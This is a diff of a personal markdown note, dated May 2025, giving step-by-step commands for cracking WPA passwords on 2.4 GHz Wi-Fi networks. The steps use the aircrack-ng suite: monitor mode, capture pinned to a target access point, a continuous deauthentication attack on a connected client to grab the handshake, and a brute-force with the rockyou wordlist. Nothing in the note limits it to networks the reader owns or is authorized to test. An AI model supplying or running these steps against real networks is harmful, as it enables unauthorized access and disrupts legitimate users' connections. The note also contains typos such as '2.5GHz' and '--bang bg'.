@@ -1,42 +1,60 @@
-## (new) Apr 21, 2025
-Found a better way, so follow this and forget 5GHz. 5GHz is unbreakable. Target 2.5GHz.
+## May, 2025
+Don't try 5 GHz frequency. 5 GHz is unbreakable IMO. Let's focus on 2.4 GHz for now. You don't see many today but you can definitely find a few even today (as of May 2025).
 
-Run this first `--band bg` is for targetting 2.4GHz.
+Here's steps:
+
+1. Check the network interface names:
+```sh
+iwconfig
+```
+- _lo_: Loopback interface -- used by the system to communicate with itself
+- _wlan0_ (or wlp0s20fe, or whatever): Wireless network interface (Wi-Fi)
+
+2. Set the network card to monitor mode:
+```sh
+sudo airmon-ng start wlan0
+```
+
+3. List available 2.5network  `--band bg` is for targetting 2.4GHz.
 ```sh
 sudo airodump-ng wlan0mon --band bg
 ```
 
-Narrow the channel if you see one that shows more connections than others. Make sure `Data` has to have value, a lot more than 0, and the lower the `PWR` (e.g., pick -23, not -88) is, the better. In this example, we're pinning the channel `11`.
+4. Narrow the channel if you see one that shows more connections than others. Make sure `Data` has to have value, a lot more than 0, and the lower the `PWR` (e.g., pick -23, not -88) is, the better. In this example, we're pinning the channel `11`.
 ```sh
 sudo airodump-ng -c 11 -w mytest -d {BSSID_OF_AP} wlan0mon
 ```
 
-Then if you see STATIONs, kill it:
+Then if you see a STATION pops up, press the spacebar to pause the terminal output, grab the BSSID of AP and of client device.
+
+We'll launch deauth against the client device:
 ```sh
 sudo aireplay-ng --deauth 0 -a {BSSID_OF_AP} -c {BSSID_OF_CLIENT (STATION)} wlan0mon
 ```
-Done. You'll see values for `eapol` in the `cap` file.
+Run it a little while;
 
-Open the file with wireshark then filter the packet using `eapol`by entering it in the filter input. You should see something.
+Now check if you captured handshakes.
+```sh
+aircrack-ng mytest-01.cap
+```
+If you successfully disconnected the target from the AP, you'll see something like below:
+```
+Encryption
+WPA (1 handshake)
+```
+Now open the file with wireshark then filter the list of packets with `eapol`. You should see some packets.
 
 ```sh
 wireshark mytest-01.cap
 ```
-Then
+
+Then brute-force the password:
 ```sh
 sudo aircrack-ng mytest.cap -w /usr/share/wordlist/rockyou.txt
 ```
 🤞🤞🤞
 
 ---
-
-
-If you find one, grab the BSSID (MAC address of AP), then run this in a new split window.
-```sh
-```sh
-sudo airodump-ng wlan0mon --bang bg
-```
-
 
 ## Troubleshoot
 
